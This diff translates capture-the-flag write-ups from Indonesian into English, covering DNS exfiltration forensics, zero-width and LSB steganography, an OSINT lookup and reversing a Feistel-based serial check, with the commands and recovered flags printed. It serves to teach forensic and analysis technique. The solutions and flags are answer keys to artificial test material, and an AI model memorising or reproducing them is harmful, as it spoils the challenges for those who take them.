+Because `simpang-lima.pcap` is very small (only 16 packets), we can display all DNS response packets (`dns.txt`) directly using `tshark`:
 
 ```bash
 $ tshark -r simpang-lima.pcap -Y "dns.txt" -T fields -e frame.time_utc -e ip.dst -e dns.qry.name -e dns.txt
@@ -1549,14 +1548,14 @@ $ tshark -r simpang-lima.pcap -Y "dns.txt" -T fields -e frame.time_utc -e ip.dst
 2026-10-11T17:03:30.049999000Z	10.26.5.99	p01.run-9.archive.lab	1/1:QVVESVQtUEFSVA==
 ```
 
-Dari 8 respons DNS TXT di atas, langsung terlihat:
-1. **`run-9`** dikirim ke `10.26.5.99` (`test-laptop`), sehingga bukan milik `terminal-TW-204`.
-2. **`run-8`** hanya memiliki bagian `1/5` dan `2/5` (tidak lengkap).
-3. **`run-7`** dikirim ke `10.26.5.17` (`terminal-TW-204`) pada pukul `17:03 UTC` dan lengkap dari **`1/5` sampai `5/5`**.
+From the 8 DNS TXT responses above, it is immediately clear:
+1. **`run-9`** was sent to `10.26.5.99` (`test-laptop`), so it does not belong to `terminal-TW-204`.
+2. **`run-8`** only contains parts `1/5` and `2/5` (incomplete).
+3. **`run-7`** was sent to `10.26.5.17` (`terminal-TW-204`) at `17:03 UTC` and is complete from **`1/5` through `5/5`**.
 
-### Langkah 3: Gabungkan Base64 & Hitung Hash SHA-256
+### Step 3: Concatenate Base64 & Compute SHA-256 Hash
 
-Kita ambil potongan Base64 dari `run-7`, gabungkan, dekode ke teks ASCII, lalu hitung SHA-256-nya langsung di terminal:
+We extract the Base64 chunks from `run-7`, concatenate them, decode to ASCII text, and compute its SHA-256 digest directly in the terminal:
 
 ```bash
 $ tshark -r simpang-lima.pcap -Y 'ip.dst == 10.26.5.17 && dns.qry.name contains "run-7" && dns.txt' -T fields -e dns.txt | cut -d: -f2 | tr -d '\n' | base64 -d
@@ -1576,26 +1575,26 @@ CF2{simpang_lima_b5531cbc45bfe17eb13942cb}
 
 ---
 title: "Soto Semarang"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: misc
 difficulty: medium
 points: 125
 flag_format: "CF2{misc_soto_semarang_...}"
-author: "Tim CF26-FDD02A8E7756"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Soto Semarang
 
-## Ringkasan
+## Summary
 
-Pemeriksaan byte mentah (`xxd`) pada `receipts.csv` mengungkap dua label yang tampak identik di layar: `kuah hangat` (dengan spasi ASCII biasa `0x20`) dan `kuah​hangat` yang disisipi karakter *Zero-Width Space* Unicode **`U+200B`** (`e2 80 8b`). Jika kita memfilter struk yang berstatus **`approved`** dengan label `kuah\xe2\x80\x8bhangat` lalu mengurutkannya berdasarkan `position`, diperoleh tepat **65 byte** berurutan (`position = 1..65`). Setelah dibuka mask XOR linier $(13i + 7) \bmod 256$, diperoleh string Base85 yang setelah didekode dan didekompresi (`zlib`) menghasilkan flag.
+Raw byte inspection (`xxd`) of `receipts.csv` reveals two labels that appear identical on screen: `kuah hangat` (with a standard ASCII space `0x20`) and `kuah​hangat` containing an embedded Unicode *Zero-Width Space* **`U+200B`** (`e2 80 8b`). Filtering for receipts with status **`approved`** and label `kuah\xe2\x80\x8bhangat`, then sorting by `position`, yields exactly **65 consecutive bytes** (`position = 1..65`). Unmasking the linear XOR mask $(13i + 7) \bmod 256$ produces a Base85 string that, once decoded and decompressed (`zlib`), reveals the flag.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca `migration.txt` & Periksa Perbedaan Byte Label di `receipts.csv`
+### Step 1: Read `migration.txt` & Inspect Label Byte Differences in `receipts.csv`
 
-Kita baca `migration.txt` lalu periksa beberapa baris awal `receipts.csv` menggunakan `xxd` untuk melihat perbedaan karakter pada kolom `label`:
+We read `migration.txt` and then inspect the first few lines of `receipts.csv` with `xxd` to spot the character difference in the `label` column:
 
 ```bash
 $ cat migration.txt
@@ -1616,13 +1615,13 @@ $ head -n 4 receipts.csv | xxd
 00000080: 312c 766f 6964 0d0a                      1,void..
 ```
 
-Terlihat jelas perbedaannya:
-- Pada struk `D819`, kata `kuah` dan `hangat` dipisahkan spasi ASCII `0x20`.
-- Pada struk `H689`, kata `kuah` dan `hangat` dipisahkan 3 byte UTF-8 **`e2 80 8b`** (*Zero-Width Space* `U+200B`).
+The difference is unmistakable:
+- In receipt `D819`, `kuah` and `hangat` are separated by an ASCII space `0x20`.
+- In receipt `H689`, `kuah` and `hangat` are separated by the 3-byte UTF-8 sequence **`e2 80 8b`** (*Zero-Width Space* `U+200B`).
 
-### Langkah 2: Filter Struk `approved` pada Kanal `U+200B` & Urutkan Posisi
+### Step 2: Filter `approved` Receipts on the `U+200B` Channel & Sort by Position
 
-Sesuai `migration.txt`, struk `void` tidak diekspor. Kita filter baris yang memiliki label `kuah\xe2\x80\x8bhangat` dan status `approved`, lalu urutkan berdasarkan kolom `position` (kolom ke-2):
+Per `migration.txt`, `void` receipts are not exported. We filter rows matching label `kuah\xe2\x80\x8bhangat` and status `approved`, then sort numerically by the `position` column (column 2):
 
 ```bash
 $ grep $'kuah\xe2\x80\x8bhangat.*,approved' receipts.csv | sort -t, -k2,2n | head -n 5
@@ -1636,18 +1635,18 @@ $ grep $'kuah\xe2\x80\x8bhangat.*,approved' receipts.csv | wc -l
 65
 ```
 
-Terdapat tepat **65 baris** berurutan untuk `position = 1` sampai `65` dengan deretan nilai `value`:
+There are exactly **65 consecutive rows** for `position = 1` through `65` with the following `value` sequence:
 ```text
 100,48,90,3,69,15,37,4,75,30,204,221,249,249,200,236,154,204,160,204,77,80,125,23,23,9,18,87,49,246,230,168,192,137,152,184,187,209,181,33,64,78,20,23,7,22,59,7,59,196,217,166,205,141,237,130,175,166,158,123,74,78,83,15,35
 ```
 
-### Langkah 3: Buka Mask XOR, Base85, dan Dekompresi `zlib`
+### Step 3: Remove the XOR Mask, Decode Base85, and Decompress `zlib`
 
-Panjang 65 byte ($13 \times 5$ karakter) merupakan panjang blok standar encoding **Base85** (52 byte biner). Stream `zlib` (`0x78 0x9c`) ketika di-encode dengan Base85 selalu diawali oleh dua karakter **`c$`** (`0x63` = 99, `0x24` = 36).
-- Pada indeks $i = 0$ (`position = 1`, `value = 100`): $100 \oplus 99 = 7$
-- Pada indeks $i = 1$ (`position = 2`, `value = 48`): $48 \oplus 36 = 20 = 13(1) + 7$
+A length of 65 bytes ($13 \times 5$ characters) matches standard **Base85** block encoding (52 binary bytes). A `zlib` stream (`0x78 0x9c`) encoded in Base85 always begins with the two characters **`c$`** (`0x63` = 99, `0x24` = 36).
+- At index $i = 0$ (`position = 1`, `value = 100`): $100 \oplus 99 = 7$
+- At index $i = 1$ (`position = 2`, `value = 48`): $48 \oplus 36 = 20 = 13(1) + 7$
 
-Ini menunjukkan tiap byte di-XOR dengan mask linier $(13i + 7) \bmod 256$. Kita lepas mask XOR tersebut lalu dekode Base85 dan `zlib`:
+This indicates each byte is XORed with the linear mask $(13i + 7) \bmod 256$. We strip the XOR mask, then decode Base85 and `zlib`:
 
 ```bash
 $ grep $'kuah\xe2\x80\x8bhangat.*,approved' receipts.csv | sort -t, -k2,2n | cut -d, -f4 | python3 -c "
@@ -1671,26 +1670,26 @@ CF2{misc_soto_semarang_7c98ebfd89841be13c7d}
 
 ---
 title: "Stasiun Tawang"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: network
 difficulty: medium
 points: 300
 flag_format: "CF2{net_stasiun_tawang_...}"
-author: "Tim CF26-FDD02A8E7756"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Stasiun Tawang
 
-## Ringkasan
+## Summary
 
-Terminal **`TW-17`** mengirim arsip terkompresi melalui query DNS berformat `session.seq.chunk.crc32.sync.archive.invalid` pada **12 Oktober 2026 pukul 09.20 WIB**. Dengan mencocokkan tabel DHCP (`dhcp.csv`), diketahui bahwa pada tanggal 12 Oktober `TW-17` menggunakan alamat IP **`192.0.2.77`**. Dari hasil ekstraksi `tshark`, setiap nomor urut (`000`–`004`) memiliki paket retransmisi duplikat serta paket pengecoh yang string `chunk`-nya sengaja dibalik. Dengan memfilter query unik dan memvalidasi nilai `CRC32` dari tiap `chunk` ASCII, kelima potongan Base32 yang sah dapat digabungkan, didekode dari Base32, dan didekompresi menggunakan `zlib` untuk memperoleh flag.
+Terminal **`TW-17`** transmitted a compressed archive via DNS queries formatted as `session.seq.chunk.crc32.sync.archive.invalid` on **12 October 2026 at 09:20 WIB**. Correlating with the DHCP lease table (`dhcp.csv`) shows that on 12 October, `TW-17` held the IP address **`192.0.2.77`**. Extraction with `tshark` reveals that each sequence number (`000`–`004`) contains duplicate retransmissions as well as decoy packets whose `chunk` string was intentionally reversed. By filtering for unique queries and validating the `CRC32` checksum of each ASCII `chunk`, the five legitimate Base32 fragments can be concatenated, Base32-decoded, and decompressed with `zlib` to recover the flag.
 
-## Solusi
+## Solution
 
-### Langkah 1: Identifikasi IP Terminal `TW-17` Saat Insiden
+### Step 1: Identify Terminal `TW-17`'s IP Address at the Time of the Incident
 
-Kita periksa isi berkas `incident.txt` dan `dhcp.csv`:
+We inspect `incident.txt` and `dhcp.csv`:
 
 ```bash
 $ cat incident.txt
@@ -1703,16 +1702,16 @@ TW-17,192.0.2.77,2026-10-12T00:00Z,2026-10-13T00:00Z
 TW-23,192.0.2.88,2026-10-12T00:00Z,2026-10-13T00:00Z
 ```
 
-Waktu insiden adalah **12 Oktober 2026 pukul 09.20 WIB** (`2026-10-12T02:20Z` dalam UTC):
-- Pada tanggal 11 Oktober, `TW-17` memakai IP `192.0.2.61` (sudah kedaluwarsa saat insiden).
-- Pada tanggal **12 Oktober** (`2026-10-12T00:00Z` s/d `2026-10-13T00:00Z`), **`TW-17`** memegang alamat IP **`192.0.2.77`**.
-- Alamat IP `192.0.2.88` adalah milik terminal lain (`TW-23`).
+The incident timestamp is **12 October 2026 at 09:20 WIB** (`2026-10-12T02:20Z` in UTC):
+- On 11 October, `TW-17` used IP `192.0.2.61` (already expired by the time of the incident).
+- On **12 October** (`2026-10-12T00:00Z` to `2026-10-13T00:00Z`), **`TW-17`** held IP address **`192.0.2.77`**.
+- IP address `192.0.2.88` belongs to another terminal (`TW-23`).
 
-Maka kita cukup memfilter lalu lintas DNS yang berasal dari `ip.src == 192.0.2.77`.
+Therefore, we only need to filter DNS traffic originating from `ip.src == 192.0.2.77`.
 
-### Langkah 2: Ekstraksi Query DNS Unik dengan `tshark`
+### Step 2: Extract Unique DNS Queries with `tshark`
 
-Kita ekstrak nama domain (`dns.qry.name`) dari paket query DNS (`dns.flags.response == 0`) yang dikirim oleh `192.0.2.77` menuju domain `sync.archive.invalid`, lalu gunakan `sort -u` untuk membuang paket retransmisi yang duplikat:
+We extract the queried domain names (`dns.qry.name`) from DNS query packets (`dns.flags.response == 0`) sent by `192.0.2.77` toward `sync.archive.invalid`, then pipe through `sort -u` to remove duplicate retransmissions:
 
 ```bash
 $ tshark -r tawang.pcap -Y 'ip.src == 192.0.2.77 && dns.flags.response == 0 && dns.qry.name contains "sync.archive.invalid"' -T fields -e dns.qry.name | sort -u
@@ -1728,11 +1727,11 @@ b7e4.004.QQ4BPF2AQCAV.399b9605.sync.archive.invalid
 b7e4.004.VACQA2FPB4QQ.399b9605.sync.archive.invalid
 ```
 
-Terlihat pola yang sangat jelas: untuk setiap nomor urut (`000` sampai `004`), terdapat 2 variasi query dengan nilai `crc32` yang sama, di mana salah satu string merupakan kebalikan (*reversed string*) dari string lainnya (misalnya `4FJMLWEHLVTR5GHOCP` adalah kebalikan dari `PCOHG5RTVLHEWLMJF4`).
+A clear pattern emerges: for every sequence number (`000` through `004`), there are 2 query variants sharing the same `crc32` value, where one string is the exact reversal (*reversed string*) of the other (for example, `4FJMLWEHLVTR5GHOCP` is the reverse of `PCOHG5RTVLHEWLMJF4`).
 
-### Langkah 3: Validasi CRC32, Dekode Base32, & Dekompresi Zlib
+### Step 3: Validate CRC32, Base32-Decode, & Decompress Zlib
 
-Kita cek kandidat mana pada tiap urutan `000`–`004` yang nilai `crc32`-nya benar-benar cocok dengan teks `chunk` ASCII-nya menggunakan utilitas `crc32` di terminal:
+We check which candidate in each sequence `000`–`004` has a `crc32` value matching its ASCII `chunk` string using the `crc32` utility in the terminal:
 
 ```bash
 $ for q in $(tshark -r tawang.pcap -Y 'ip.src == 192.0.2.77 && dns.flags.response == 0 && dns.qry.name contains "sync.archive.invalid"' -T fields -e dns.qry.name | sort -u); do
@@ -1749,7 +1748,7 @@ done
 004: VACQA2FPB4QQ (crc32=399b9605 VALID)
 ```
 
-Setelah kelima potongan yang valid (`000` s/d `004`) digabungkan dan diberi padding `====` agar panjang Base32 menjadi kelipatan 8 karakter (`84 + 4 = 88`), kita dekode dengan `base32 -d` dan dekompresi stream `zlib`-nya:
+After concatenating all five valid fragments (`000` through `004`) and appending `====` padding so the Base32 length is a multiple of 8 characters (`84 + 4 = 88`), we decode with `base32 -d` and decompress the `zlib` stream:
 
 ```bash
 $ printf "PCOHG5RTVLHEWLMJF4XESLGOFTGYWL2JFRH4YS4PG5HDGMRWWOYERNKMJW3DAS2NWFEDGMNVVACQA2FPB4QQ====" | base32 -d | python3 -c "import sys,zlib; print(zlib.decompress(sys.stdin.buffer.read()).decode())"
@@ -1766,26 +1765,26 @@ CF2{net_stasiun_tawang_3f23688e9ec86ed8f458}
 
 ---
 title: "Tahu Gimbal"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: osint
 difficulty: easy
 points: 50
-flag_format: "CF2{osint_tahu_gimbal_<24 karakter pertama SHA256(teks tersebut)>}"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{osint_tahu_gimbal_<first 24 characters of SHA256(that text)>}"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Tahu Gimbal
 
-## Ringkasan
+## Summary
 
-Berdasarkan `ulasan.txt`, target yang dicari adalah lapak milik **Mas Bambang** dengan **gerobak hijau** di **sektor timur** yang berstatus **aktif**. Dari `direktori.csv`, satu-satunya baris yang memenuhi seluruh kriteria tersebut adalah **`LP-118`** (`Bambang Tri Laksono,hijau,timur,0427,aktif`) dengan nomor tempat **`0427`**. String `LP-118|0427` menghasilkan 24 karakter pertama SHA-256 `ae8ce48b3354a033921df804`.
+Based on `ulasan.txt`, the target stall belongs to **Mas Bambang** with a **green cart** (`gerobak hijau`) in the **eastern sector** (`sektor timur`) with status **active** (`aktif`). In `direktori.csv`, the only row matching all of these criteria is **`LP-118`** (`Bambang Tri Laksono,hijau,timur,0427,aktif`) with stall spot number **`0427`**. The string `LP-118|0427` produces the first 24 SHA-256 characters `ae8ce48b3354a033921df804`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca `ulasan.txt` dan Filter `direktori.csv`
+### Step 1: Read `ulasan.txt` and Filter `direktori.csv`
 
-Kita periksa isi `ulasan.txt` dan seluruh isi `direktori.csv`:
+We check the contents of `ulasan.txt` and filter `direktori.csv`:
 
 ```bash
 $ cat ulasan.txt
@@ -1795,18 +1794,18 @@ $ grep "Bambang.*hijau,timur,.*,aktif" direktori.csv
 LP-118,Bambang Tri Laksono,hijau,timur,0427,aktif
 ```
 
-Dari hasil pencarian tersebut diperoleh:
+From this search result, we obtain:
 - `ID_LAPAK`: **`LP-118`**
 - `NOMOR_TEMPAT`: **`0427`**
 
-Maka jawaban kanonis dengan format `ID_LAPAK|NOMOR_TEMPAT` adalah:
+Thus, the canonical answer in `ID_LAPAK|NOMOR_TEMPAT` format is:
 ```text
 LP-118|0427
 ```
 
-### Langkah 2: Hitung Hash SHA-256 Flag
+### Step 2: Compute the Flag SHA-256 Hash
 
-Kita hitung SHA-256 dari string `LP-118|0427` tanpa newline:
+We compute the SHA-256 digest of `LP-118|0427` without a trailing newline:
 
 ```bash
 $ printf "LP-118|0427" | sha256sum
@@ -1823,26 +1822,26 @@ CF2{osint_tahu_gimbal_ae8ce48b3354a033921df804}
 
 ---
 title: "Tanjung Mas"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: reverse
 difficulty: medium
 points: 300
 flag_format: "CF2{rev_tanjung_mas_...}"
-author: "Tim CF26-FDD02A8E7756"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Tanjung Mas
 
-## Ringkasan
+## Summary
 
-Binary ELF 64-bit `manifest` menerima argumen `SERIAL8` sepanjang 8 byte, membaginya menjadi dua nilai `uint32` little-endian $(L_0, R_0)$, lalu mengenkripsinya melalui **16 putaran jaringan Feistel** menggunakan 16 kunci putaran di `.rodata` (`0x2080`). Hasil akhirnya dibandingkan terhadap $(L_{16}, R_{16}) = (\text{0xbdae4507}, \text{0x781b2a2c})$. Dengan membalikkan ke-16 putaran Feistel tersebut dari belakang ke depan, diperoleh serial **`SKcnbmGE`**, yang ketika dijalankan melalui `./manifest SKcnbmGE` langsung mencetak flag.
+The 64-bit ELF binary `manifest` takes an 8-byte `SERIAL8` argument, splits it into two little-endian `uint32` values $(L_0, R_0)$, and encrypts them through a **16-round Feistel network** using 16 round keys stored in `.rodata` (`0x2080`). The final state is compared against $(L_{16}, R_{16}) = (\text{0xbdae4507}, \text{0x781b2a2c})$. By inverting all 16 Feistel rounds in reverse order, we recover the serial **`SKcnbmGE`**, which prints the flag immediately when passed to `./manifest SKcnbmGE`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca Instruksi & Disassembly Binary `manifest`
+### Step 1: Read Instructions & Disassemble the `manifest` Binary
 
-Kita periksa isi `README.txt`, lalu bongkar instruksi assembly pada section `.text` dan konstanta pada `.rodata` menggunakan `objdump`:
+We check `README.txt`, then disassemble the `.text` section and inspect the constants in `.rodata` using `objdump`:
 
 ```bash
 $ cat README.txt
@@ -1869,12 +1868,12 @@ $ objdump -d -M intel -j .text manifest
     1228: 89 fe                 mov    esi,edi
     122a: 49 39 c8              cmp    r8,rcx
     122d: 75 e1                 jne    1210
-    122f: 81 ff 07 45 ae bd     cmp    edi,0xbdae4507         # cek L_16 == 0xbdae4507
+    122f: 81 ff 07 45 ae bd     cmp    edi,0xbdae4507         # check L_16 == 0xbdae4507
     1235: 0f 85 c6 00 00 00     jne    1301
-    123b: 3d 2c 2a 1b 78        cmp    eax,0x781b2a2c         # cek R_16 == 0x781b2a2c
+    123b: 3d 2c 2a 1b 78        cmp    eax,0x781b2a2c         # check R_16 == 0x781b2a2c
 ```
 
-Kita lihat juga isi `.rodata` pada offset `0x2080`:
+We also inspect the contents of `.rodata` at offset `0x2080`:
 
 ```bash
 $ objdump -s -j .rodata manifest
@@ -1893,16 +1892,16 @@ Contents of section .rodata:
  20b0 a4a975b0 ff9bb613 86d6260e 8f3ab8a9  ..u.......&..:..
 ```
 
-### Langkah 2: Balikkan 16 Putaran Feistel
+### Step 2: Invert the 16 Feistel Rounds
 
-Pada setiap putaran $i \in \{0, \dots, 15\}$, fungsi Feistel yang dijalankan pada alamat `0x1210`–`0x122d` adalah:
+In each round $i \in \{0, \dots, 15\}$, the Feistel round function executed at addresses `0x1210`–`0x122d` is:
 $$f(R, K_i) = \left(\text{ROL}_{32}(R \oplus K_i,\; 5) + \text{ROL}_{32}(R,\; 13)\right) \bmod 2^{32}$$
 $$L_{i+1} = R_i, \quad R_{i+1} = L_i \oplus f(R_i, K_i)$$
 
-Untuk membalikkan tiap putaran dari $(L_{16}, R_{16}) = (\text{0xbdae4507}, \text{0x781b2a2c})$ kembali ke $(L_0, R_0)$, kita cukup menghitung mundur untuk $K_{15}$ turun ke $K_0$:
+To invert each round from $(L_{16}, R_{16}) = (\text{0xbdae4507}, \text{0x781b2a2c})$ back to $(L_0, R_0)$, we simply step backward from $K_{15}$ down to $K_0$:
 $$R_i = L_{i+1}, \quad L_i = R_{i+1} \oplus f(L_{i+1}, K_i)$$
 
-Kita jalankan perhitungan invers Feistel tersebut di terminal:
+We run the inverse Feistel calculation in the terminal:
 
 ```bash
 $ python3 -c "
@@ -1918,9 +1917,9 @@ print(struct.pack('<II', L, R).decode())
 SKcnbmGE
 ```
 
-### Langkah 3: Jalankan `./manifest` dengan Serial yang Dipulihkan
+### Step 3: Run `./manifest` with the Recovered Serial
 
-Setelah mendapatkan serial **`SKcnbmGE`**, kita jalankan langsung binary `./manifest` dengan argumen tersebut:
+Having recovered the serial **`SKcnbmGE`**, we execute `./manifest` directly with it as the argument:
 
 ```bash
 $ ./manifest SKcnbmGE
@@ -1937,62 +1936,62 @@ CF2{rev_tanjung_mas_7d666448bc5641697c86}
 
 ---
 title: "Tugu Muda"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: forensics
 difficulty: hard
 points: 500
 flag_format: "CF2{for_tugu_muda_...}"
-author: "Tim CF26-FDD02A8E7756"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Tugu Muda
 
-## Ringkasan
+## Summary
 
-Sebuah ekspor arsip terjadi pada **12 Oktober 2026 pukul 00.04 WIB**. Tantangan ini meminta kita mengorelasikan log kejadian kamera (`camera-events.csv` dalam zona waktu UTC) dengan jadwal rotasi sandi radio (`radio-shifts.csv` dalam zona waktu WIB/UTC+7) untuk menemukan citra pembawa pesan, nilai `nonce`, dan `phrase` yang aktif. Selanjutnya, muatan diekstrak dari LSB kanal Biru (B) pada koordinat piksel yang diacak secara deterministik dan didekripsi mengikuti spesifikasi frame `TM3` pada `format-ekspor.txt`.
+An archive export occurred on **12 October 2026 at 00:04 WIB**. This challenge requires correlating camera event logs (`camera-events.csv` in UTC) with the radio passphrase rotation schedule (`radio-shifts.csv` in WIB/UTC+7) to identify the carrier image, `nonce`, and active `phrase`. Next, the payload is extracted from the Blue (B) channel LSBs at deterministically shuffled pixel coordinates and decrypted according to the `TM3` frame specification in `format-ekspor.txt`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Korelasi Waktu Insiden (WIB vs UTC)
+### Step 1: Correlate Incident Timestamps (WIB vs UTC)
 
-Waktu ekspor arsip pada soal adalah **12 Oktober 2026 pukul 00.04 WIB** (`2026-10-12T00:04:00+07:00`).
+The archive export time given in the challenge is **12 October 2026 at 00:04 WIB** (`2026-10-12T00:04:00+07:00`).
 
-1. **Log Kamera (`camera-events.csv`):**
-   Karena kolom waktu pada `camera-events.csv` menggunakan UTC (`WIB - 7 jam`), maka `2026-10-12 00:04:00 WIB` setara dengan **`2026-10-11T17:04:00Z`**. Baris yang cocok pada `camera-events.csv` adalah:
+1. **Camera Log (`camera-events.csv`):**
+   Because the timestamp column in `camera-events.csv` uses UTC (`WIB - 7 hours`), `2026-10-12 00:04:00 WIB` corresponds to **`2026-10-11T17:04:00Z`**. The matching row in `camera-events.csv` is:
    ```text
    export,2026-10-11T17:04:00Z,kamera-42.png,TM-7419
    ```
-   Dari sini diperoleh berkas target **`kamera-42.png`** dan nilai nonce **`TM-7419`**.
+   This yields the target file **`kamera-42.png`** and the nonce **`TM-7419`**.
 
-2. **Jadwal Sandi Radio (`radio-shifts.csv`):**
-   Waktu `2026-10-12T00:04:00+07:00` berada di dalam interval `[2026-10-12T00:00:00+07:00, 2026-10-12T00:15:00+07:00)`. Baris yang cocok pada `radio-shifts.csv` adalah:
+2. **Radio Passphrase Schedule (`radio-shifts.csv`):**
+   The timestamp `2026-10-12T00:04:00+07:00` falls inside the interval `[2026-10-12T00:00:00+07:00, 2026-10-12T00:15:00+07:00)`. The matching row in `radio-shifts.csv` is:
    ```text
    2026-10-12T00:00:00+07:00,2026-10-12T00:15:00+07:00,lentera-menjaga-arah
    ```
-   Dari sini diperoleh sandi radio aktif (`phrase`): **`lentera-menjaga-arah`**.
+   This gives the active radio passphrase (`phrase`): **`lentera-menjaga-arah`**.
 
-### Langkah 2: Ekstraksi PRNG LSB & Dekripsi Frame TM3
+### Step 2: PRNG LSB Extraction & TM3 Frame Decryption
 
-Mengikuti spesifikasi pada `format-ekspor.txt`:
-- Turunkan kunci enkripsi dan autentikasi: `key = SHA256(UTF8("lentera-menjaga-arah|TM-7419"))`.
-- Kumpulkan kandidat koordinat piksel `(x, y)` secara raster (`y` dari atas ke bawah, `x` dari kiri ke kanan) yang memenuhi `(x + 2*y) % 5 == 0`.
-- Acak urutan kandidat memakai `random.Random(int.from_bytes(SHA256(UTF8("TM-7419")).digest(), "big")).shuffle(candidates)`.
-- Baca bit paling rendah (LSB) kanal Biru (`B & 1`) sesuai urutan list hasil pengacakan, lalu susun per 8 bit menjadi byte secara MSB-first.
-- Parse struktur frame `TM3`:
-  - 3 byte magic header: `ASCII "TM3"`
-  - 2 byte panjang ciphertext (`uint16 big-endian`)
-  - `ciphertext` sepanjang nilai `uint16` tersebut
-  - 16 byte tag autentikasi `HMAC-SHA256(key, ciphertext)[:16]`
-- Setelah tag HMAC terverifikasi cocok, dekripsi `ciphertext` dengan melakukan XOR terhadap keystream blok `SHA256(key || counter_uint32_be)` mulai dari `counter = 0`, lalu dekompresi hasilnya dengan `zlib`.
+Following the specification in `format-ekspor.txt`:
+- Derive the encryption and authentication key: `key = SHA256(UTF8("lentera-menjaga-arah|TM-7419"))`.
+- Collect candidate pixel coordinates `(x, y)` in raster order (`y` top-to-bottom, `x` left-to-right) satisfying `(x + 2*y) % 5 == 0`.
+- Shuffle the candidate list using `random.Random(int.from_bytes(SHA256(UTF8("TM-7419")).digest(), "big")).shuffle(candidates)`.
+- Read the least significant bit (LSB) of the Blue channel (`B & 1`) in the shuffled order, then pack every 8 bits into bytes MSB-first.
+- Parse the `TM3` frame structure:
+  - 3-byte magic header: `ASCII "TM3"`
+  - 2-byte ciphertext length (`uint16 big-endian`)
+  - `ciphertext` of that `uint16` length
+  - 16-byte authentication tag `HMAC-SHA256(key, ciphertext)[:16]`
+- Once the HMAC tag is verified, decrypt `ciphertext` by XORing it against the counter-mode keystream blocks `SHA256(key || counter_uint32_be)` starting at `counter = 0`, then decompress the result with `zlib`.
 
-Jalankan skrip solver:
+Run the solver script:
 
 ```bash
 python3 tugu_muda_analysis/solve.py
 ```
 
-Skrip lengkap:
+Full script:
 
 ```python
 #!/usr/bin/env python3
@@ -2076,7 +2075,7 @@ if __name__ == "__main__":
     solve()
 ```
 
-Hasil:
+Output:
 
 ```text
 Decryption successful. HMAC Verified: True
